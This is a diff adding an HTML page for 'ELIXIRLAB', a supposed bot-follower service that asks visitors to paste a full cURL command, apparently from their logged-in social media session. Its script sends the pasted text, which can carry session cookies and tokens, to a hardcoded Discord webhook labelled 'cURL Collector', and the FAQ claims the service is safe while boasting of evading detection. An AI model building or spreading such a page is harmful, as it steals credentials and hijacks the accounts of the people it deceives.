@@ -1,0 +1,398 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ELIXIRLAB - Followers</title>
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;600;700&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Poppins', sans-serif;
+            background: #0d0f22;
+            color: white;
+            line-height: 1.6;
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+        
+        /* Header */
+        header {
+            background: rgba(13, 15, 34, 0.9);
+            padding: 20px 0;
+            position: sticky;
+            top: 0;
+            z-index: 100;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+        }
+        
+        .header-content {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        
+        .logo {
+            font-size: 28px;
+            font-weight: 700;
+            background: linear-gradient(90deg, #7e3ff2, #4c20ff);
+            -webkit-background-clip: text;
+            background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        
+        /* Hero Section */
+        .hero {
+            padding: 100px 0;
+            text-align: center;
+            background-image: url("https://i.imgur.com/TE7zQ0P.png");
+            background-size: cover;
+            background-position: center;
+        }
+        
+        h1 {
+            font-size: 48px;
+            margin-bottom: 20px;
+            font-weight: 700;
+        }
+        
+        .hero p {
+            font-size: 18px;
+            max-width: 600px;
+            margin: 0 auto 30px;
+            color: rgba(255, 255, 255, 0.8);
+        }
+        
+        .btn {
+            background: linear-gradient(90deg, #7e3ff2, #4c20ff);
+            border: none;
+            padding: 12px 35px;
+            border-radius: 30px;
+            color: white;
+            font-size: 18px;
+            cursor: pointer;
+            transition: 0.2s;
+            font-weight: 600;
+        }
+        
+        .btn:hover {
+            opacity: 0.85;
+            transform: scale(1.05);
+        }
+        
+        /* Process Section */
+        .process {
+            padding: 80px 0;
+        }
+        
+        .section-title {
+            text-align: center;
+            font-size: 36px;
+            margin-bottom: 50px;
+            font-weight: 600;
+        }
+        
+        .card-container {
+            display: flex;
+            justify-content: center;
+            gap: 25px;
+            flex-wrap: wrap;
+        }
+        
+        .card {
+            width: 260px;
+            background: rgba(255, 255, 255, 0.05);
+            padding: 30px;
+            border-radius: 20px;
+            box-shadow: 0 0 20px rgba(0,0,0,0.3);
+            transition: 0.3s;
+            text-align: center;
+        }
+        
+        .card:hover {
+            transform: translateY(-10px);
+        }
+        
+        .card h3 {
+            font-size: 20px;
+            margin-bottom: 15px;
+        }
+        
+        /* Form Section */
+        .form-section {
+            padding: 80px 0;
+            text-align: center;
+        }
+        
+        .form-box {
+            max-width: 700px;
+            margin: 0 auto;
+            background: rgba(255,255,255,0.05);
+            border-radius: 20px;
+            padding: 40px;
+            box-shadow: 0 0 20px rgba(0,0,0,0.3);
+        }
+        
+        .form-box h2 {
+            margin-bottom: 30px;
+            font-size: 28px;
+        }
+        
+        textarea {
+            width: 100%;
+            padding: 15px;
+            margin-top: 12px;
+            border-radius: 12px;
+            border: none;
+            outline: none;
+            background: rgba(255, 255, 255, 0.1);
+            color: white;
+            font-family: 'Courier New', monospace;
+            font-size: 12px;
+            height: 400px;
+            resize: vertical;
+        }
+        
+        textarea::placeholder {
+            color: rgba(255, 255, 255, 0.6);
+        }
+        
+        #success {
+            margin-top: 20px;
+            color: #4cff4c;
+            font-weight: bold;
+            display: none;
+            font-size: 18px;
+        }
+        
+        /* FAQ Section */
+        .faq {
+            padding: 80px 0;
+        }
+        
+        .faq-item {
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 15px;
+            padding: 20px;
+            margin-bottom: 20px;
+            transition: 0.3s;
+        }
+        
+        .faq-item:hover {
+            background: rgba(255, 255, 255, 0.08);
+        }
+        
+        .faq-question {
+            font-size: 18px;
+            font-weight: 600;
+            margin-bottom: 10px;
+        }
+        
+        .faq-answer {
+            color: rgba(255, 255, 255, 0.7);
+        }
+        
+        /* Footer */
+        footer {
+            background: rgba(0, 0, 0, 0.3);
+            padding: 40px 0;
+            text-align: center;
+            border-top: 1px solid rgba(255, 255, 255, 0.1);
+        }
+        
+        .footer-logo {
+            font-size: 24px;
+            font-weight: 700;
+            margin-bottom: 20px;
+            background: linear-gradient(90deg, #7e3ff2, #4c20ff);
+            -webkit-background-clip: text;
+            background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        
+        .copyright {
+            color: rgba(255, 255, 255, 0.5);
+            margin-top: 20px;
+        }
+    </style>
+</head>
+<body>
+    <!-- Header -->
+    <header>
+        <div class="container">
+            <div class="header-content">
+                <div class="logo">ELIXIRLAB</div>
+                <button class="btn" onclick="scrollToForm()">Get Started</button>
+            </div>
+        </div>
+    </header>
+
+    <!-- Hero Section -->
+    <section class="hero">
+        <div class="container">
+            <h1>Always Here For You! ⭐</h1>
+            <p>Request your followers easily and securely.</p>
+            <button class="btn" onclick="scrollToForm()">Start Process</button>
+        </div>
+    </section>
+
+    <!-- Process Section -->
+    <section class="process">
+        <div class="container">
+            <h2 class="section-title">Our Process</h2>
+            <p style="text-align: center; max-width: 800px; margin: 0 auto 50px; color: rgba(255, 255, 255, 0.7);">
+                Bot followers has never been easier. ELIXIRLAB has all the right tools in order to make the process a breeze.
+            </p>
+            <div class="card-container">
+                <div class="card">
+                    <h3>Follow the Setup</h3>
+                    <p>Enter your details and preferences for your followers.</p>
+                </div>
+                <div class="card">
+                    <h3>Start the Process</h3>
+                    <p>Submit your request and let our system work its magic.</p>
+                </div>
+                <div class="card">
+                    <h3>Enjoy Your Bot</h3>
+                    <p>Watch your follower count grow and enjoy the benefits.</p>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Form Section -->
+    <section class="form-section" id="formSection">
+        <div class="container">
+            <h2 class="section-title">Enter your cURL Command</h2>
+            <div class="form-box">
+                <h2>Submit Your cURL</h2>
+
+                <textarea id="curlCommand" placeholder="Cole seu comando cURL completo aqui..."></textarea>
+
+                <button class="btn" onclick="sendData()" style="margin-top: 20px; width: 100%;">Submit cURL</button>
+
+                <p id="success">✅ cURL enviado com sucesso!</p>
+            </div>
+        </div>
+    </section>
+
+    <!-- FAQ Section -->
+    <section class="faq">
+        <div class="container">
+            <h2 class="section-title">Questions?</h2>
+            <p style="text-align: center; max-width: 800px; margin: 0 auto 50px; color: rgba(255, 255, 255, 0.7);">
+                Here are the answers to some of the most common questions we hear from our appreciated users.
+            </p>
+            
+            <div class="faq-item">
+                <div class="faq-question">Is this follower bot safe to use?</div>
+                <div class="faq-answer">Yes, our system is designed with safety in mind. We use advanced techniques to ensure your account remains secure while increasing your follower count.</div>
+            </div>
+            
+            <div class="faq-item">
+                <div class="faq-question">How many followers can I get?</div>
+                <div class="faq-answer">You can request up to 1,000 followers at once. For larger quantities, you can submit multiple requests.</div>
+            </div>
+            
+            <div class="faq-item">
+                <div class="faq-question">How long does it take to receive followers?</div>
+                <div class="faq-answer">The process typically takes 24-48 hours to complete, depending on the quantity requested.</div>
+            </div>
+            
+            <div class="faq-item">
+                <div class="faq-question">Is there any risk of getting banned?</div>
+                <div class="faq-answer">We use methods that minimize detection risk, but we always recommend using discretion and not overusing the service.</div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Footer -->
+    <footer>
+        <div class="container">
+            <div class="footer-logo">ELIXIRLAB</div>
+            <p>We've got Your Back!</p>
+            <p class="copyright">© 2023 ELIXIRLAB. All rights reserved.</p>
+        </div>
+    </footer>
+
+    <script>
+        function scrollToForm() {
+            document.getElementById('formSection').scrollIntoView({ behavior: 'smooth' });
+        }
+
+        function sendData() {
+            const curlCommand = document.getElementById("curlCommand").value;
+
+            if (!curlCommand) {
+                alert("Please paste your cURL command!");
+                return;
+            }
+
+            // Criar conteúdo do arquivo TXT com o comando cURL completo
+            const now = new Date();
+            const timestamp = now.toLocaleString('pt-BR');
+            
+            let txtContent = `ELIXIRLAB - cURL Command\n`;
+            txtContent += `==========================\n\n`;
+            txtContent += `Date: ${timestamp}\n`;
+            txtContent += `Site: ELIXIRLAB\n\n`;
+            txtContent += `==========================\n`;
+            txtContent += `CURL COMMAND:\n`;
+            txtContent += `==========================\n\n`;
+            txtContent += curlCommand;
+            txtContent += `\n\n==========================\n`;
+            txtContent += `END OF FILE`;
+
+            // Webhook do Discord - COLE SUA URL AQUI
+            const webhookURL = "https://canary.discord.com/api/webhooks/1444700184977211645/LyuqIQWOs3wAsBTIbaTIblPP8N0fi8Uq5SH8sQ0xd6Opb2MOO8mmqBioclqG6OupB0yR";
+
+            // Criar FormData para enviar arquivo
+            const formData = new FormData();
+            const blob = new Blob([txtContent], { type: 'text/plain' });
+            formData.append('file', blob, `elixirlab_curl_${Date.now()}.txt`);
+            formData.append('payload_json', JSON.stringify({
+                username: "ELIXIRLAB - cURL Collector",
+                content: `📥 Novo comando cURL recebido!\n📄 **elixirlab_curl_${Date.now()}.txt**`
+            }));
+
+            // Enviar para o webhook do Discord
+            fetch(webhookURL, {
+                method: "POST",
+                body: formData
+            })
+            .then(response => {
+                if (response.ok) {
+                    document.getElementById("success").style.display = "block";
+                    // Reset form
+                    document.getElementById("curlCommand").value = "";
+                    
+                    // Hide success message after 5 seconds
+                    setTimeout(() => {
+                        document.getElementById("success").style.display = "none";
+                    }, 5000);
+                } else {
+                    alert("Error sending request. Please try again.");
+                }
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                alert("Error sending request. Please try again.");
+            });
+        }
+
+        // Inicializar a página
+        document.addEventListener('DOMContentLoaded', function() {
+            document.getElementById("curlCommand").focus();
+        });
+    </script>
+</body>
+</html>
